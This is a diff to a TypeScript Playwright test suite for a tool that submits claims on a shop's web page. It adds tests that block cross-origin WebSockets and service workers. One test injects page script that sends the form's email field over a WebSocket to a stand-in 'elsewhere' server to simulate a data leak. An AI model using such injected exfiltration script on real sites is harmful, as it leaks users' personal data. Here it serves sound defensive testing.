@@ -17,7 +17,7 @@ const chromiumAvailable = await chromium.launch({ headless: true }).then(
 
 const SITE = readFileSync("sites/shop-a/index.html", "utf8").replace(">€ 329.00<", ">€ 309.00<");
 
-/** Serves `html` at / on a free localhost port, and counts every request. */
+/** Serves `html` at / on a free localhost port, and counts every request, WebSocket upgrades included. */
 async function serve(html: () => string): Promise<{ server: Server; url: string; hits: string[] }> {
   const hits: string[] = [];
   const server = createServer((request, response) => {
@@ -27,6 +27,10 @@ async function serve(html: () => string): Promise<{ server: Server; url: string;
     } else {
       response.writeHead(404).end();
     }
+  });
+  server.on("upgrade", (request, socket) => {
+    hits.push(`UPGRADE ${request.url}`);
+    socket.destroy();
   });
   await new Promise<void>((resolve) => server.listen(0, "localhost", resolve));
   return { server, url: `http://localhost:${(server.address() as AddressInfo).port}/`, hits };
@@ -82,6 +86,43 @@ describe.skipIf(!chromiumAvailable)("the Playwright submitter against Shop A's p
     const { code } = await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"]);
     expect(code).toBe(0);
     expect(elsewhere.hits).toEqual([]);
+  });
+
+  /** Shop A's page, where the receipt shows only once `waitFor` (page script) has settled or 3 s have passed. */
+  const receiptAfter = (waitFor: string) =>
+    SITE.replace(
+      'document.getElementById("thanks").style.display = "block";',
+      `var show = function () { document.getElementById("thanks").style.display = "block"; };
+       Promise.race([new Promise(function (resolve) { ${waitFor} }), new Promise(function (resolve) { setTimeout(resolve, 3000); })]).then(show, show);`,
+    );
+
+  it("closes WebSockets to another origin, so the filled-in form can't leave that way", { timeout: 30_000 }, async () => {
+    const leak = elsewhere.url.replace("http:", "ws:");
+    page = receiptAfter(
+      `var ws = new WebSocket("${leak}collect?email=" + encodeURIComponent(document.getElementById("email").value));
+       ws.onopen = ws.onerror = ws.onclose = resolve;`,
+    );
+    const run = cli();
+    const { code } = await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"]);
+    expect(code).toBe(0);
+    expect(elsewhere.hits).toEqual([]);
+  });
+
+  it("lets a WebSocket to the shop's own origin through", { timeout: 30_000 }, async () => {
+    page = receiptAfter(
+      `var ws = new WebSocket("${shop.url.replace("http:", "ws:")}live");
+       ws.onopen = ws.onerror = ws.onclose = resolve;`,
+    );
+    const run = cli();
+    expect((await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"])).code).toBe(0);
+    expect(shop.hits).toContain("UPGRADE /live");
+  });
+
+  it("blocks service workers, which could outlive the page", { timeout: 30_000 }, async () => {
+    page = receiptAfter(`navigator.serviceWorker.register("/sw.js").then(resolve, resolve);`);
+    const run = cli();
+    expect((await run.run(["send", "claim", "shop-a", "A-1000001", "--confirm"])).code).toBe(0);
+    expect(shop.hits).not.toContain("GET /sw.js");
   });
 
   it("keeps the claim drafted when the page has no claim form", { timeout: 30_000 }, async () => {
